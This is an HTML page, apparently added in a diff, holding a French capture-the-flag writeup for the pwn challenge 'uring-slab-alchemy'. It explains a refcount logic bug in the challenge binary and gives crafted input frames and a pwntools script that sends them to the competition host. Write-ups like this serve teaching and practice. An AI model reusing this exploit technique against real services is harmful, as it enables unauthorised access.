@@ -1,0 +1,239 @@
+<!doctype html>
+<html lang="fr" data-root="../"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>the-darknova--uring-slab-alchemy · pwn · Writeups NCTF26 · z3n_</title>
+<meta name="description" content="Writeup du challenge the-darknova--uring-slab-alchemy (pwn) — NCTF26, équipe z3n_.">
+<meta property="og:title" content="the-darknova--uring-slab-alchemy · pwn · Writeups NCTF26 · z3n_">
+<meta property="og:description" content="Writeup du challenge the-darknova--uring-slab-alchemy (pwn) — NCTF26, équipe z3n_.">
+<meta property="og:type" content="website">
+<meta name="theme-color" content="#0c0d0a">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' rx='7' fill='%230c0d0a'/%3E%3Ctext x='5' y='22' font-family='monospace' font-weight='700' font-size='17' fill='%23ece7da'%3Ez%3C/text%3E%3Crect x='16' y='20' width='11' height='3.5' fill='%23ffce00'/%3E%3C/svg%3E">
+<script>(function(){var r=document.documentElement,t=null;try{t=localStorage.getItem('z3n-theme')}catch(e){}if(t!=='dark'&&t!=='light')t=matchMedia('(prefers-color-scheme: dark)').matches?'dark':'light';r.dataset.theme=t;r.classList.add('js')})()</script>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Bricolage+Grotesque:opsz,wght@12..96,400..800&display=swap">
+<link rel="stylesheet" href="../assets/style.css">
+</head><body>
+<div class="prog" aria-hidden="true"></div><header class="top"><button class="ib menu" type="button" data-menu aria-label="Ouvrir la navigation"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"><path d="M4 7h16M4 12h16M4 17h10"/></svg></button><a class="wm" href="../index.html" aria-label="z3n_ — accueil">z3n<i>_</i></a><span class="wm-sub">NCTF26 · writeups</span><span class="sp"></span><button class="ib find" type="button" data-find aria-label="Rechercher"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"><circle cx="11" cy="11" r="7"/><path d="M20 20l-3.6-3.6"/></svg><span>Rechercher</span><kbd>Ctrl K</kbd></button><button class="ib" type="button" data-theme-toggle aria-label="Basculer clair / sombre"><svg class="sun" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg><svg class="moon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M20 14.5A8 8 0 0 1 9.5 4a8 8 0 1 0 10.5 10.5z"/></svg></button><a class="ib" href="https://github.com/H1v3-lab/togo-cyber-arena-2026-writeups" aria-label="Code source sur GitHub"><svg viewBox="0 0 24 24" fill="currentColor"><path d="M12 2a10 10 0 0 0-3.16 19.49c.5.09.68-.22.68-.48v-1.7c-2.78.6-3.37-1.34-3.37-1.34-.46-1.16-1.11-1.47-1.11-1.47-.91-.62.07-.6.07-.6 1 .07 1.53 1.03 1.53 1.03.9 1.52 2.34 1.08 2.91.83.09-.65.35-1.09.63-1.34-2.22-.25-4.55-1.11-4.55-4.94 0-1.09.39-1.98 1.03-2.68-.1-.25-.45-1.27.1-2.64 0 0 .84-.27 2.75 1.02a9.6 9.6 0 0 1 5 0c1.91-1.29 2.75-1.02 2.75-1.02.55 1.37.2 2.39.1 2.64.64.7 1.03 1.59 1.03 2.68 0 3.84-2.34 4.68-4.57 4.93.36.31.68.92.68 1.85v2.74c0 .27.18.58.69.48A10 10 0 0 0 12 2z"/></svg></a></header><div class="shell hu" style="--h:4"><nav class="side" aria-label="Tous les writeups">
+<details class="hu" style="--h:25"><summary>ai <small>4</small></summary><div class="items">
+<a href="../ai/agent-tool-abuse.html">agent-tool-abuse</a>
+<a href="../ai/ai1-naive-guard.html">ai1-naive-guard</a>
+<a href="../ai/ai2-output-filter.html">ai2-output-filter</a>
+<a href="../ai/ai3-tool-abuse.html">ai3-tool-abuse</a>
+</div></details>
+<details class="hu" style="--h:173"><summary>boot2root <small>2</small></summary><div class="items">
+<a href="../boot2root/0xfle1j4i--devlog.html">0xfle1j4i--devlog</a>
+<a href="../boot2root/komisergio--pala.html">komisergio--pala</a>
+</div></details>
+<details class="hu" style="--h:321"><summary>cloud <small>10</small></summary><div class="items">
+<a href="../cloud/artifacts-imds.html">artifacts-imds</a>
+<a href="../cloud/artifacts-oidc.html">artifacts-oidc</a>
+<a href="../cloud/backup-imds.html">backup-imds</a>
+<a href="../cloud/backup-oidc.html">backup-oidc</a>
+<a href="../cloud/billing-imds.html">billing-imds</a>
+<a href="../cloud/billing-oidc.html">billing-oidc</a>
+<a href="../cloud/cdn-imds.html">cdn-imds</a>
+<a href="../cloud/cdn-oidc.html">cdn-oidc</a>
+<a href="../cloud/gateway-imds.html">gateway-imds</a>
+<a href="../cloud/the-darknova--oci-layer-timebomb.html">the-darknova--oci-layer-timebomb</a>
+</div></details>
+<details class="hu" style="--h:110"><summary>crypto <small>9</small></summary><div class="items">
+<a href="../crypto/algorithme123--kpepsi-clearing.html">algorithme123--kpepsi-clearing</a>
+<a href="../crypto/algorithme123--togocel-legacy.html">algorithme123--togocel-legacy</a>
+<a href="../crypto/boazak--sokode-crypto.html">boazak--sokode-crypto</a>
+<a href="../crypto/boazak--yeye.html">boazak--yeye</a>
+<a href="../crypto/the-darknova--zk-transcript.html">the-darknova--zk-transcript</a>
+<a href="../crypto/thierry8petstar--pagouda.html">thierry8petstar--pagouda</a>
+<a href="../crypto/thierry8petstar--state-of-the-stream.html">thierry8petstar--state-of-the-stream</a>
+<a href="../crypto/thierry8petstar--the-last-oracle.html">thierry8petstar--the-last-oracle</a>
+<a href="../crypto/tlv-vault.html">tlv-vault</a>
+</div></details>
+<details class="hu" style="--h:258"><summary>cti <small>1</small></summary><div class="items">
+<a href="../cti/the-darknova--sandworm-beacon.html">the-darknova--sandworm-beacon</a>
+</div></details>
+<details class="hu" style="--h:46"><summary>forensics <small>10</small></summary><div class="items">
+<a href="../forensics/algorithme123--coupure-sokode.html">algorithme123--coupure-sokode</a>
+<a href="../forensics/evasion-timeline.html">evasion-timeline</a>
+<a href="../forensics/fullaccess5--operation-virement-fantome.html">fullaccess5--operation-virement-fantome</a>
+<a href="../forensics/mem-struct.html">mem-struct</a>
+<a href="../forensics/oxdefault--le-chant-du-mono.html">oxdefault--le-chant-du-mono</a>
+<a href="../forensics/oxdefault--pressure.html">oxdefault--pressure</a>
+<a href="../forensics/sqlite-wal.html">sqlite-wal</a>
+<a href="../forensics/sram-retention.html">sram-retention</a>
+<a href="../forensics/the-darknova--chronos-hid.html">the-darknova--chronos-hid</a>
+<a href="../forensics/the-darknova--mirage-3.html">the-darknova--mirage-3</a>
+</div></details>
+<details class="hu" style="--h:194"><summary>hardware <small>2</small></summary><div class="items">
+<a href="../hardware/spi-eeprom.html">spi-eeprom</a>
+<a href="../hardware/vcd-fsm.html">vcd-fsm</a>
+</div></details>
+<details class="hu" style="--h:343"><summary>ics <small>1</small></summary><div class="items">
+<a href="../ics/komisergio--adjengre.html">komisergio--adjengre</a>
+</div></details>
+<details class="hu" style="--h:131"><summary>iot <small>1</small></summary><div class="items">
+<a href="../iot/the-darknova--canfd-ecu-glitch.html">the-darknova--canfd-ecu-glitch</a>
+</div></details>
+<details class="hu" style="--h:279"><summary>misc <small>5</small></summary><div class="items">
+<a href="../misc/44r0nmeta--neverlost.html">44r0nmeta--neverlost</a>
+<a href="../misc/heartbeat.html">heartbeat</a>
+<a href="../misc/oxdefault--overheard.html">oxdefault--overheard</a>
+<a href="../misc/oxdefault--perfect.html">oxdefault--perfect</a>
+<a href="../misc/thierry8petstar--oui-ou-non-1.html">thierry8petstar--oui-ou-non-1</a>
+</div></details>
+<details class="hu" style="--h:67"><summary>mobile <small>6</small></summary><div class="items">
+<a href="../mobile/boazak--akodesewa-shield.html">boazak--akodesewa-shield</a>
+<a href="../mobile/deeplink-guard.html">deeplink-guard</a>
+<a href="../mobile/obfuscated-strings.html">obfuscated-strings</a>
+<a href="../mobile/prefs-vault.html">prefs-vault</a>
+<a href="../mobile/root-gate.html">root-gate</a>
+<a href="../mobile/webview-bridge.html">webview-bridge</a>
+</div></details>
+<details class="hu" style="--h:216"><summary>osint <small>2</small></summary><div class="items">
+<a href="../osint/social-export.html">social-export</a>
+<a href="../osint/wayback-diff.html">wayback-diff</a>
+</div></details>
+<details class="hu" style="--h:4" open><summary>pwn <small>9</small></summary><div class="items">
+<a href="../pwn/algorithme123--aneho-manifestd.html">algorithme123--aneho-manifestd</a>
+<a href="../pwn/boazak--niamtougou-fmt.html">boazak--niamtougou-fmt</a>
+<a href="../pwn/format-string-101.html">format-string-101</a>
+<a href="../pwn/heap-note.html">heap-note</a>
+<a href="../pwn/komisergio--koutammakou.html">komisergio--koutammakou</a>
+<a href="../pwn/proto-fuzz.html">proto-fuzz</a>
+<a href="../pwn/ret2csu-ish.html">ret2csu-ish</a>
+<a href="../pwn/the-darknova--ring-ipc.html">the-darknova--ring-ipc</a>
+<a class="on" aria-current="page" href="../pwn/the-darknova--uring-slab-alchemy.html">the-darknova--uring-slab-alchemy</a>
+</div></details>
+<details class="hu" style="--h:152"><summary>reverse <small>11</small></summary><div class="items">
+<a href="../reverse/boazak--kantoure-vm.html">boazak--kantoure-vm</a>
+<a href="../reverse/java-cafe.html">java-cafe</a>
+<a href="../reverse/keygen-me.html">keygen-me</a>
+<a href="../reverse/maze-vm.html">maze-vm</a>
+<a href="../reverse/oxdefault--hogbe-la-machine-de-l-exode.html">oxdefault--hogbe-la-machine-de-l-exode</a>
+<a href="../reverse/packed-vm-lite.html">packed-vm-lite</a>
+<a href="../reverse/pyc-ghost.html">pyc-ghost</a>
+<a href="../reverse/stack-vm.html">stack-vm</a>
+<a href="../reverse/synthvm.html">synthvm</a>
+<a href="../reverse/thierry8petstar--bytecode-yeye.html">thierry8petstar--bytecode-yeye</a>
+<a href="../reverse/thierry8petstar--stateful-vm.html">thierry8petstar--stateful-vm</a>
+</div></details>
+<details class="hu" style="--h:300"><summary>stego <small>4</small></summary><div class="items">
+<a href="../stego/algorithme123--atakpame-zero-width.html">algorithme123--atakpame-zero-width</a>
+<a href="../stego/algorithme123--rn1-last-photo.html">algorithme123--rn1-last-photo</a>
+<a href="../stego/en2eavor--sayen-game.html">en2eavor--sayen-game</a>
+<a href="../stego/twin-palette.html">twin-palette</a>
+</div></details>
+<details class="hu" style="--h:89"><summary>sysadmin <small>1</small></summary><div class="items">
+<a href="../sysadmin/unit-eval.html">unit-eval</a>
+</div></details>
+<details class="hu" style="--h:237"><summary>web <small>4</small></summary><div class="items">
+<a href="../web/jwt-forge.html">jwt-forge</a>
+<a href="../web/path-traversal-archive.html">path-traversal-archive</a>
+<a href="../web/sqlite-union.html">sqlite-union</a>
+<a href="../web/the-darknova--graphql-ast-alchemist.html">the-darknova--graphql-ast-alchemist</a>
+</div></details>
+</nav><main class="doc"><div class="doc-in"><header class="wh"><div class="crumb"><a href="../index.html">Writeups</a><span>/</span><a class="tag" href="../index.html#pwn">pwn</a></div><h1><span class="au">the-darknova--</span>uring-slab-alchemy</h1><div class="meta"><span><b>2 min</b> de lecture</span><span><b>5</b> blocs de code</span><span><a href="#script-joint"><b>1</b> script joint</a></span><span><b>9</b> / 9 en pwn</span><span>équipe <b>z3n_</b></span></div></header><article class="md"><h2>URING SLAB ALCHEMY (pwn, 347 pts)</h2>
+<h3>Analyse statique</h3>
+<p>Binaire <code>uring_alchemy</code> (x86-64, PIE, NX, canary pile, Partial RELRO, strippé), tout dans <code>main</code> (reverse via <code>r2 -A -c pdf/pdc</code>). Il lit jusqu'à 4 « frames » de 16 octets (32 hex chars) depuis stdin, interprétées comme commandes sur <code>pool[4]</code> (zone statique à <code>0x4080</code>, 4 slots de 16 octets) :</p>
+<pre><code class="language-c">struct slot { uint32_t ref; uint32_t active; uint64_t acc; }; // 16 octets, pool[4] à 0x4080
+</code></pre>
+<p>Layout d'une frame (8 premiers octets lus en <code>rax</code>, 8 derniers en <code>rdi</code>) :
+- <code>byte0</code> = opcode : <code>1</code>=INIT_SLOT, <code>2</code>=DRAIN_BATCH, <code>3</code>=REBIND_AUTH, <code>0xFE</code>=honeypot diagnostic (leurre)
+- <code>byte1</code> = flags (DRAIN_BATCH seulement, doit être <code>0x81</code>)
+- <code>byte2</code> = slot (0..3), vérifié <code>&lt; 4</code>
+- <code>byte4-5</code> = batch_id (int16, DRAIN_BATCH, doit être négatif)
+- <code>byte8-15</code> = valeur 64 bits (<code>X</code> pour INIT_SLOT, <code>Y</code> pour REBIND_AUTH)</p>
+<p>Sémantique :
+- <code>INIT_SLOT(slot,X)</code> → <code>pool[slot] = {ref=2, active=1, acc = 0x517cc1b727220a95 ^ X}</code>
+- <code>DRAIN_BATCH(slot, flags=0x81, batch_id&lt;0)</code> → <code>pool[slot].ref = max(ref-2,0)</code>, <strong>sans jamais modifier <code>active</code></strong>. C'est le paradoxe de l'énoncé : « congédier tous les serviteurs (ref) d'un emplacement sans jamais lui retirer son titre de noblesse (active) ».
+- <code>REBIND_AUTH(slot,Y)</code> → exige <code>ref==0 &amp;&amp; active==1</code> (slot « drainé mais toujours actif »), puis <code>pool[slot].acc = rol(pool[slot].acc,7) ^ Y</code>.</p>
+<p>À la fin des 4 frames (ou sur EOF), condition de victoire : <code>pool[0].acc == 0x414c4348454d5921</code> (+ <code>active==1</code>) → impression du flag. Le binaire local n'a qu'un placeholder <code>NCTF{REDACTED}</code> à cet endroit ; seul le serveur distant imprime le vrai flag.</p>
+<h3>Exploit (aucune corruption mémoire nécessaire — pur « logic bug »)</h3>
+<p>Une seule paire INIT→DRAIN suffit pour amener <code>ref</code> à 0 tout en gardant <code>active=1</code>, puis un seul REBIND_AUTH pose la valeur <code>acc</code> exacte voulue :</p>
+<pre><code class="language-python">MASK = (1&lt;&lt;64)-1
+rol = lambda v,n: ((v&lt;&lt;n)|(v&gt;&gt;(64-n))) &amp; MASK
+CONST  = 0x517cc1b727220a95
+target = 0x414c4348454d5921
+X  = 0
+Y  = rol(CONST ^ X, 7) ^ target   # = 0xff2c98dbd4481389
+</code></pre>
+<p>4 frames (32 hex chars chacune) :</p>
+<pre><code>01000000000000000000000000000000   # INIT_SLOT(slot=0, X=0)
+02810000ffff00000000000000000000   # DRAIN_BATCH(slot=0, flags=0x81, batch_id=-1)
+0300000000000000891348d4db982cff   # REBIND_AUTH(slot=0, Y=0xff2c98dbd4481389)
+01000100000000000000000000000000   # filler: INIT_SLOT(slot=1, X=0) -- n'affecte pas pool[0]
+</code></pre>
+<p>Script (pwntools) :</p>
+<pre><code class="language-python">from pwn import *
+p = remote('ymhnrlgblpsmjvju.t.ctf.tg', 1337, ssl=True)
+frames = [
+  '01000000000000000000000000000000',
+  '02810000ffff00000000000000000000',
+  '0300000000000000891348d4db982cff',
+  '01000100000000000000000000000000',
+]
+for f in frames:
+    p.sendline(f.encode())
+print(p.recvall(timeout=3).decode())
+</code></pre>
+<h3>Résultat</h3>
+<p>Testé d'abord localement (confirme <code>acc=0x414c4348454d5921</code> puis « Slab Alchemy Validated! » avec placeholder <code>NCTF{REDACTED}</code>), puis contre l'instance distante fournie par un équipier (<code>ncat --ssl ymhnrlgblpsmjvju.t.ctf.tg 1337</code>) :</p>
+<pre><code>[*] Slot 0 initialized (ref=2, acc=0x517cc1b727220a95)
+[*] Slot 0 batch drained with negative batch_id (ref=0, active=1)
+[*] Slot 0 rebind auth updated (acc=0x414c4348454d5921)
+[*] Slot 1 initialized (ref=2, acc=0x517cc1b727220a95)
+[+] Slab Alchemy Validated! Vault Flag Unlocked:
+    NCTF{REDACTED}
+</code></pre>
+<p><strong>Flag : <code>NCTF{REDACTED}</code></strong></p>
+<p>Décoy ignoré : l'opcode <code>0xFE</code> affiche un honeypot explicite <code>NCTF{REDACTED}</code> (texte « Diagnostic honeypot triggered » dans le binaire) — non soumis comme sérieux.</p><h2 id="script-joint">Script joint</h2><pre data-file="solve.py" data-href="the-darknova--uring-slab-alchemy/solve.py"><code class="language-python">#!/usr/bin/env python3
+from pwn import *
+
+MASK = (1 &lt;&lt; 64) - 1
+
+
+def rol(v, n):
+    v &amp;= MASK
+    return ((v &lt;&lt; n) | (v &gt;&gt; (64 - n))) &amp; MASK
+
+
+def frame(op, flags, slot, batch_id_u16, qword_val):
+    import struct
+    b = bytearray(16)
+    b[0] = op &amp; 0xff
+    b[1] = flags &amp; 0xff
+    b[2] = slot &amp; 0xff
+    b[3] = 0
+    b[4] = batch_id_u16 &amp; 0xff
+    b[5] = (batch_id_u16 &gt;&gt; 8) &amp; 0xff
+    b[6] = 0
+    b[7] = 0
+    b[8:16] = struct.pack('&lt;Q', qword_val &amp; MASK)
+    return b.hex()
+
+
+CONST = 0x517cc1b727220a95
+TARGET = 0x414c4348454d5921
+
+X = 0
+Y1 = rol(CONST ^ X, 7) ^ TARGET
+
+frames = [
+    frame(1, 0, 0, 0, X),          # INIT_SLOT slot0, X=0
+    frame(2, 0x81, 0, 0xFFFF, 0),  # DRAIN_BATCH slot0, flags=0x81, batch_id=-1
+    frame(3, 0, 0, 0, Y1),         # REBIND_AUTH slot0, Y1
+    frame(1, 0, 1, 0, 0),          # filler: INIT_SLOT slot1 (harmless)
+]
+
+host = args.HOST or 'ymhnrlgblpsmjvju.t.ctf.tg'
+port = int(args.PORT or 1337)
+
+p = remote(host, port, ssl=True)
+for f in frames:
+    p.sendline(f.encode())
+
+print(p.recvall(timeout=5).decode(errors='replace'))
+</code></pre></article><nav class="pn" id="voisins" aria-label="Writeups voisins"><a class="pv hu" style="--h:4" href="../pwn/the-darknova--ring-ipc.html"><small>← précédent · <b>pwn</b></small><span>the-darknova--ring-ipc</span></a><a class="nx hu" style="--h:152" href="../reverse/boazak--kantoure-vm.html"><small><b>reverse</b> · suivant →</small><span>boazak--kantoure-vm</span></a></nav><footer class="foot"><a href="../index.html">← Tous les writeups</a><span class="sp"></span><span>Équipe z3n_ · NCTF26</span></footer></div></main><aside class="toc" aria-label="Sommaire"><div class="toc-t">Sur cette page</div></aside></div><div class="scrim"></div><button class="up" type="button" aria-label="Remonter"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M12 19V5M6 11l6-6 6 6"/></svg></button>
+<script defer src="../assets/data.js"></script>
+<script defer src="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.9.0/highlight.min.js"></script>
+<script defer src="../assets/app.js"></script>
+</body></html>
